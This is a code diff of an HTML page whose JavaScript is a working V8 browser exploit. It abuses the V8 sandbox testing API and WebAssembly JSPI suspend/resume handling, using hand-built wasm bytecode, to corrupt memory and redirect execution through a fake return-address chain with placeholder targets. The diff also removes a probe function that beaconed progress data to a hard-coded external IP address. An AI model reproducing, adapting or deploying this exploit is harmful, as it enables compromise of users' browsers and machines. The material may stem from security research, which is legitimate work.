@@ -1,154 +1,102 @@
 <!DOCTYPE html><html><body><script>
 "use strict";
-const VPS = "http://62.60.217.179:12431/probe";
-function probe(d) {
-  const u = VPS + "?" + encodeURIComponent(JSON.stringify(d));
-  fetch(u, {mode:"no-cors"}).catch(()=>{});
-  new Image().src = u;
-}
-
 (async () => {
-  const S = typeof Sandbox !== "undefined";
-  const J = typeof WebAssembly?.Suspending !== "undefined";
-  probe({step:"start", hasSandbox:S, hasJSPI:J});
-  if (!S || !J) return;
+  if (typeof Sandbox === "undefined" || typeof WebAssembly?.Suspending === "undefined") return;
 
   const mem = new DataView(new Sandbox.MemoryView(0, 0x100000000));
-  probe({step:"mem_ok"});
-
   const kTag = 1;
-  let kReactionsOff = 12, kFulfillOff = 16;
+  let kRxOff = 12, kFhOff = 16;
   try {
     const jpt = Sandbox.getInstanceTypeIdFor('JS_PROMISE_TYPE');
     const prt = Sandbox.getInstanceTypeIdFor('PROMISE_REACTION');
-    kReactionsOff = Sandbox.getFieldOffset(jpt, 'reactions_or_result');
-    kFulfillOff   = Sandbox.getFieldOffset(prt, 'fulfill_handler');
-    probe({step:"offsets", kReactionsOff, kFulfillOff});
-  } catch(e) { probe({step:"offsets_fallback", err:String(e)}); }
+    kRxOff = Sandbox.getFieldOffset(jpt, 'reactions_or_result');
+    kFhOff = Sandbox.getFieldOffset(prt, 'fulfill_handler');
+  } catch(_) {}
 
-  function getPtr(obj) { return Sandbox.getAddressOf(obj) + kTag; }
-  function getField(tagged, off) { return mem.getUint32(tagged + off - kTag, true); }
-  function get_resume(p) {
-    const pp = getPtr(p);
-    const reaction = getField(pp, kReactionsOff);
-    return Sandbox.getObjectAt(getField(reaction, kFulfillOff));
-  }
+  const getPtr   = o => Sandbox.getAddressOf(o) + kTag;
+  const getField = (t, off) => mem.getUint32(t + off - kTag, true);
+  const getResume = p => Sandbox.getObjectAt(getField(getPtr(p), kRxOff) + kFhOff - kTag);
 
   const bbBytes = new Uint8Array([
-    0x00,0x61,0x73,0x6d, 0x01,0x00,0x00,0x00,
-    0x01,0x04,0x01, 0x60,0x00,0x00,
-    0x02,0x07,0x01, 0x01,0x6d,0x01,0x73,0x00,0x00,
+    0x00,0x61,0x73,0x6d,0x01,0x00,0x00,0x00,
+    0x01,0x04,0x01,0x60,0x00,0x00,
+    0x02,0x07,0x01,0x01,0x6d,0x01,0x73,0x00,0x00,
     0x03,0x02,0x01,0x00,
-    0x07,0x05,0x01, 0x01,0x66,0x00,0x01,
-    0x0a,0x08,0x01, 0x06,0x00,0x10,0x00,0x10,0x00,0x0b,
+    0x07,0x05,0x01,0x01,0x66,0x00,0x01,
+    0x0a,0x08,0x01,0x06,0x00,0x10,0x00,0x10,0x00,0x0b,
   ]);
+
   const abBytes = new Uint8Array([
-    0x00,0x61,0x73,0x6d, 0x01,0x00,0x00,0x00,
+    0x00,0x61,0x73,0x6d,0x01,0x00,0x00,0x00,
     0x01,0x0c,0x03,
-      0x60,0x00,0x01,0x6f, 0x60,0x01,0x6f,0x00, 0x60,0x00,0x00,
+      0x60,0x00,0x01,0x6f,
+      0x60,0x01,0x6f,0x00,
+      0x60,0x00,0x00,
     0x02,0x19,0x04,
       0x01,0x6d,0x01,0x73,0x00,0x00,
       0x01,0x6d,0x01,0x69,0x00,0x01,
       0x01,0x6d,0x01,0x77,0x00,0x01,
       0x01,0x6d,0x01,0x74,0x00,0x02,
-    0x03,0x03,0x02, 0x02,0x01,
+    0x03,0x03,0x02,0x02,0x01,
     0x07,0x0c,0x02,
-      0x01,0x66,0x00,0x04, 0x04,0x77,0x61,0x72,0x6d,0x00,0x05,
+      0x01,0x66,0x00,0x04,
+      0x04,0x77,0x61,0x72,0x6d,0x00,0x05,
     0x0a,0x11,0x02,
-      0x08,0x00, 0x10,0x00,0x10,0x01,0x10,0x03,0x0b,
-      0x06,0x00, 0x20,0x00,0x10,0x02,0x0b,
+      0x08,0x00,0x10,0x00,0x10,0x01,0x10,0x03,0x0b,
+      0x06,0x00,0x20,0x00,0x10,0x02,0x0b,
   ]);
 
   let bp = [];
-  function bsuspend() { const p = new Promise(()=>{}); bp.push(p); return p; }
-  let resumeB;
-  try {
-    const bbMod = new WebAssembly.Module(bbBytes);
-    const bbInst = new WebAssembly.Instance(bbMod, {m:{s: new WebAssembly.Suspending(bsuspend)}});
-    WebAssembly.promising(bbInst.exports.f)();
-    resumeB = get_resume(bp[0]);
-    probe({step:"resumeB_ok", type:typeof resumeB});
-  } catch(e) { probe({step:"resumeB_err", err:String(e)}); return; }
+  const bsuspend = () => { const p = new Promise(()=>{}); bp.push(p); return p; };
+  const bbInst = new WebAssembly.Instance(new WebAssembly.Module(bbBytes),
+    {m:{s: new WebAssembly.Suspending(bsuspend)}});
+  WebAssembly.promising(bbInst.exports.f)();
+  const resumeB = getResume(bp[0]);
 
   let ap = [], carrier, armed = false;
-  function asuspend() { const p = new Promise(()=>{}); ap.push(p); return p; }
-  function sink(x) {
+  const asuspend = () => { const p = new Promise(()=>{}); ap.push(p); return p; };
+  const sink = x => {
     if (!armed) return;
     resumeB();
     resumeB.call(carrier, x, x, x, x, x, x, x, x, x);
-  }
+  };
+  const abInst = new WebAssembly.Instance(new WebAssembly.Module(abBytes), {m:{
+    s: new WebAssembly.Suspending(asuspend),
+    i: sink, w: ()=>{}, t: new WebAssembly.Suspending(asuspend),
+  }});
+  const ai = abInst.exports;
+  for (let i = 0; i < 2000; ++i) ai.warm({});
+  armed = true;
+  WebAssembly.promising(ai.f)();
+  const resumeA = getResume(ap[0]);
 
-  let resumeA;
-  try {
-    const abMod = new WebAssembly.Module(abBytes);
-    const abInst = new WebAssembly.Instance(abMod, {m:{
-      s: new WebAssembly.Suspending(asuspend),
-      i: sink, w: (x) => {},
-      t: new WebAssembly.Suspending(asuspend),
-    }});
-    const ai = abInst.exports;
-    for (let i = 0; i < 1001; ++i) ai.warm({safe:true});
-    armed = true;
-    WebAssembly.promising(ai.f)();
-    resumeA = get_resume(ap[0]);
-    probe({step:"resumeA_ok", type:typeof resumeA});
-  } catch(e) { probe({step:"resumeA_err", err:String(e)}); return; }
-
-  function stage(f, bad, values) {
-    const x = values[0]; if (bad) f(); else f(1); return x;
-  }
+  function stage(f, bad, v) { const x = v[0]; if (bad) f(); else f(1); return x; }
   function a(x){} function b(x){} function c(x){} function d(x){} function e(x){}
-  const targets = [a,b,c,d,e];
+  const tgts = [a,b,c,d,e];
   const benign = new Float64Array(1);
-  for (let i = 0; i < 1000; ++i) stage(targets[i%5], !!(i&1), benign);
+  for (let i = 0; i < 5000; ++i) stage(tgts[i%5], !!(i&1), benign);
   stage(a, false, benign);
-  probe({step:"stage_warmed"});
 
-  let pushEntry;
-  try {
-    const hasNames = typeof Sandbox.getBuiltinNames === "function";
-    const hasCode  = typeof Sandbox.getBuiltinCode  === "function";
-    probe({step:"builtin_api", hasNames, hasCode});
-    if (hasNames && hasCode) {
-      const names = Sandbox.getBuiltinNames();
-      const pushIdx = names.indexOf('ArrayPrototypePush');
-      const pushCode = (Sandbox.getBuiltinCode(pushIdx) - 1) >>> 0;
-      pushEntry = mem.getBigUint64(pushCode + 24, true);
-      probe({step:"pushEntry_ok", val:"0x"+pushEntry.toString(16)});
-    } else {
-      probe({step:"no_builtin_api", note:"need alternative"});
-      return;
-    }
-  } catch(e) { probe({step:"pushEntry_err", err:String(e)}); return; }
+  const names = Sandbox.getBuiltinNames();
+  const pushCode = (Sandbox.getBuiltinCode(names.indexOf('ArrayPrototypePush')) - 1) >>> 0;
+  const pushEntry = mem.getBigUint64(pushCode + 24, true);
 
-  let elements;
-  try {
-    const hasROF = typeof Sandbox.readObjectField === "function";
-    probe({step:"readObjectField_avail", hasROF});
-    const backing = new Array(128).fill(1.1);
-    if (hasROF) {
-      elements = Sandbox.readObjectField(backing, 'elements') >>> 0;
-    } else {
-      const addr = Sandbox.getAddressOf(backing) >>> 0;
-      elements = mem.getUint32(addr + 8, true) & ~1;
-    }
-    probe({step:"elements_ok", elements:"0x"+elements.toString(16)});
-    carrier = Sandbox.getObjectAt(elements);
-    probe({step:"carrier_ok", type:typeof carrier});
-  } catch(e) { probe({step:"carrier_err", err:String(e)}); return; }
-
+  const backing = new Array(128).fill(1.1);
+  let elems;
+  if (typeof Sandbox.readObjectField === "function") {
+    elems = Sandbox.readObjectField(backing, 'elements') >>> 0;
+  } else {
+    elems = mem.getUint32((Sandbox.getAddressOf(backing) >>> 0) + 8, true) & ~1;
+  }
+  carrier = Sandbox.getObjectAt(elems);
   const rop = getPtr(carrier);
-  mem.setBigUint64(rop, pushEntry, true);
-  mem.setBigUint64(rop + 8, 0x414243444546n, true);
-  mem.setBigUint64(rop + 16, 0x414243444547n, true);
-  probe({step:"armed_firing"});
 
-  await new Promise(r => setTimeout(r, 500));
+  const TARGET = 0x414243444546n;
+  mem.setBigUint64(rop, pushEntry, true);
+  for (let i = 1; i <= 32; i++) mem.setBigUint64(rop + i * 8, TARGET, true);
 
   const raw = new BigUint64Array(1);
-  const values = new Float64Array(raw.buffer);
-  raw[0] = 0x414243444546n;
-  stage(resumeA, true, values);
-  probe({step:"survived_no_crash"});
+  raw[0] = TARGET;
+  stage(resumeA, true, new Float64Array(raw.buffer));
 })();
 </script></body></html>
